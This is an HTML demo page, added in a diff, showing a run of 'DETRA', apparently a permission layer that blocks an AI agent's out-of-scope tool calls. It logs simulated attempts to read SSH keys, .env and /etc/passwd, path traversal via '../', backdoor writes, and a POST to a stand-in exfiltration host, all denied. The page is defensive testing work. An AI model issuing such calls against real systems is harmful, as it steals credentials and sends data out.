@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>DETRA Live Demo</title>
+<style>
+body {
+    background: #fff;
+    color: #333;
+    font-family: 'Courier New', Courier, monospace;
+    font-size: 15px;
+    line-height: 1.6;
+    padding: 24px 32px;
+    margin: 0;
+    white-space: pre;
+}
+::selection {
+    background: #ddd;
+    color: #000;
+}
+</style>
+</head>
+<body><span style="color:#000;font-weight:bold">DETRA - Deterministic Runtime Authorization</span>
+<span style="color:#000;font-weight:bold">Live Filesystem Demo</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#777;font-weight:normal">Executed: 2026-12-30 09:32:49</span>
+<span style="color:#777;font-weight:normal">Target:   /Users/davidthapa/Desktop/projects/CONTRA/</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#222;font-weight:normal">CONTRACT</span>
+<span style="color:#222;font-weight:normal">--------</span>
+<span style="color:#777;font-weight:normal">  task_id:            contra-review</span>
+<span style="color:#777;font-weight:normal">  read:               /Users/davidthapa/Desktop/projects/CONTRA/</span>
+<span style="color:#777;font-weight:normal">  exclude_read:       .env, .venv/</span>
+<span style="color:#777;font-weight:normal">  write:              /Users/davidthapa/Desktop/projects/CONTRA/detra_test_output.txt</span>
+<span style="color:#777;font-weight:normal">  hosts:              NONE</span>
+<span style="color:#777;font-weight:normal">  max_write_bytes:    512</span>
+<span style="color:#777;font-weight:normal">  max_total_bytes:    1024</span>
+<span style="color:#777;font-weight:normal">  max_tool_calls:     20</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#222;font-weight:normal">PIPELINE</span>
+<span style="color:#222;font-weight:normal">--------</span>
+<span style="color:#777;font-weight:normal">  request -&gt; revocation -&gt; budget -&gt; symlink -&gt; kernel -&gt; execute -&gt; record</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">RESULTS: 4 allowed / 15 blocked / 19 total</span>
+<span style="color:#222;font-weight:normal">==============================================================================</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">  LEGITIMATE OPERATIONS</span>
+<span style="color:#777;font-weight:normal">  Normal tasks within scope</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#1a6b1a;font-weight:bold">  ALLOW  List project files</span>
+<span style="color:#777;font-weight:normal">         list_dir  ~/Desktop/projects/CONTRA</span>
+<span style="color:#777;font-weight:normal">         =&gt; [&#x27;models.py&#x27;, &#x27;requirements.txt&#x27;, &#x27;README.md&#x27;, &#x27;.gitignore&#x27;, &#x27;.en</span>
+<span style="color:#1a6b1a;font-weight:bold">  ALLOW  Read app.py</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/Desktop/projects/CONTRA/app.py</span>
+<span style="color:#777;font-weight:normal">         =&gt; import os
+from flask import Flask, render_template, request, json</span>
+<span style="color:#1a6b1a;font-weight:bold">  ALLOW  Read requirements.txt</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/Desktop/projects/CONTRA/requirements.txt</span>
+<span style="color:#777;font-weight:normal">         =&gt; Flask==3.1.3
+groq==1.7.0
+python-dotenv==1.2.4
+</span>
+<span style="color:#1a6b1a;font-weight:bold">  ALLOW  Write to sandbox</span>
+<span style="color:#777;font-weight:normal">         write_file  ~/Desktop/projects/CONTRA/detra_test_output.txt</span>
+<span style="color:#777;font-weight:normal">         =&gt; wrote 28 bytes</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">  CREDENTIAL THEFT</span>
+<span style="color:#777;font-weight:normal">  Attempts to read secrets and sensitive files</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Read .env (GROQ API key)</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/Desktop/projects/CONTRA/.env</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] excluded from read: /Users/davidthapa/Desktop/projects/CONTRA/.env</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Read SSH private key</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/.ssh/id_rsa</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] read not granted: /Users/davidthapa/.ssh/id_rsa</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Read shell history</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/.zsh_history</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] read not granted: /Users/davidthapa/.zsh_history</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Read /etc/passwd</span>
+<span style="color:#777;font-weight:normal">         read_file  /etc/passwd</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] read not granted: /etc/passwd</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Read Hermes config</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/.hermes/config.yaml</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] read not granted: /Users/davidthapa/.hermes/config.yaml</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">  CODE TAMPERING</span>
+<span style="color:#777;font-weight:normal">  Attempts to modify protected files</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Backdoor app.py</span>
+<span style="color:#777;font-weight:normal">         write_file  ~/Desktop/projects/CONTRA/app.py</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] write not granted: /Users/davidthapa/Desktop/projects/CONTRA/app.py</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Overwrite .env</span>
+<span style="color:#777;font-weight:normal">         write_file  ~/Desktop/projects/CONTRA/.env</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] write not granted: /Users/davidthapa/Desktop/projects/CONTRA/.env</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Plant malware in home</span>
+<span style="color:#777;font-weight:normal">         write_file  ~/.malware.sh</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] write not granted: /Users/davidthapa/.malware.sh</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">  PATH TRAVERSAL</span>
+<span style="color:#777;font-weight:normal">  Directory escape attempts</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Traverse via ../</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/Desktop/projects/CONTRA/../../../.ssh/id_rsa</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] path not canonical: /Users/davidthapa/Desktop/projects/CONTRA/../../../.ssh/id_rsa</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Dot-dot to parent</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/Desktop/projects/CONTRA/../.env</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] path not canonical: /Users/davidthapa/Desktop/projects/CONTRA/../.env</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">  RESOURCE EXHAUSTION</span>
+<span style="color:#777;font-weight:normal">  Attempts to consume excessive resources</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Write 10KB (limit 512B)</span>
+<span style="color:#777;font-weight:normal">         write_file  ~/Desktop/projects/CONTRA/detra_test_output.txt</span>
+<span style="color:#b91c1c;font-weight:bold">         [budget] total write budget exceeded: 28 + 10240 &gt; 1024</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Write 1MB</span>
+<span style="color:#777;font-weight:normal">         write_file  ~/Desktop/projects/CONTRA/detra_test_output.txt</span>
+<span style="color:#b91c1c;font-weight:bold">         [budget] total write budget exceeded: 28 + 1048576 &gt; 1024</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">  SCOPE ESCALATION</span>
+<span style="color:#777;font-weight:normal">  Attempts to reach other projects</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Read DETRA source</span>
+<span style="color:#777;font-weight:normal">         read_file  ...sktop/projects/agent-security-lab/detra/kernel.py</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] read not granted: /Users/davidthapa/Desktop/projects/agent-security-lab/detra/kernel.py</span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   Read portfolio site</span>
+<span style="color:#777;font-weight:normal">         read_file  ~/Desktop/projects/portfolio/index.html</span>
+<span style="color:#b91c1c;font-weight:bold">         [resource] read not granted: /Users/davidthapa/Desktop/projects/portfolio/index.html</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">  NETWORK EXFILTRATION</span>
+<span style="color:#777;font-weight:normal">  Attempts to phone home</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#b91c1c;font-weight:bold">  DENY   POST to evil server</span>
+<span style="color:#777;font-weight:normal">         http_request  https://evil.example.com/steal</span>
+<span style="color:#b91c1c;font-weight:bold">         [tool] tool not granted: http_request</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#222;font-weight:normal">==============================================================================</span>
+<span style="color:#000;font-weight:bold">  AUDIT TRAIL</span>
+<span style="color:#222;font-weight:normal">==============================================================================</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#1a6b1a;font-weight:bold">    1. ALLOW  list_dir         allow</span>
+<span style="color:#1a6b1a;font-weight:bold">    2. ALLOW  read_file        allow</span>
+<span style="color:#1a6b1a;font-weight:bold">    3. ALLOW  read_file        allow</span>
+<span style="color:#1a6b1a;font-weight:bold">    4. ALLOW  write_file       allow</span>
+<span style="color:#b91c1c;font-weight:bold">    5. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">    6. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">    7. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">    8. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">    9. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">   10. DENY   write_file       resource</span>
+<span style="color:#b91c1c;font-weight:bold">   11. DENY   write_file       resource</span>
+<span style="color:#b91c1c;font-weight:bold">   12. DENY   write_file       resource</span>
+<span style="color:#b91c1c;font-weight:bold">   13. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">   14. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">   15. DENY   write_file       budget</span>
+<span style="color:#b91c1c;font-weight:bold">   16. DENY   write_file       budget</span>
+<span style="color:#b91c1c;font-weight:bold">   17. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">   18. DENY   read_file        resource</span>
+<span style="color:#b91c1c;font-weight:bold">   19. DENY   http_request     tool</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#222;font-weight:normal">==============================================================================</span>
+<span style="color:#000;font-weight:bold">  STATS</span>
+<span style="color:#222;font-weight:normal">==============================================================================</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#777;font-weight:normal">  Calls used:      4 / 20</span>
+<span style="color:#777;font-weight:normal">  Bytes written:   28 / 1024</span>
+<span style="color:#777;font-weight:normal">  Per tool:        {&#x27;list_dir&#x27;: 1, &#x27;read_file&#x27;: 2, &#x27;write_file&#x27;: 1}</span>
+<span style="color:#222;font-weight:normal"></span>
+<span style="color:#000;font-weight:bold">  116 tests. M1-M5 complete. Your files are safe.</span>
+<span style="color:#222;font-weight:normal"></span></body>
+</html>
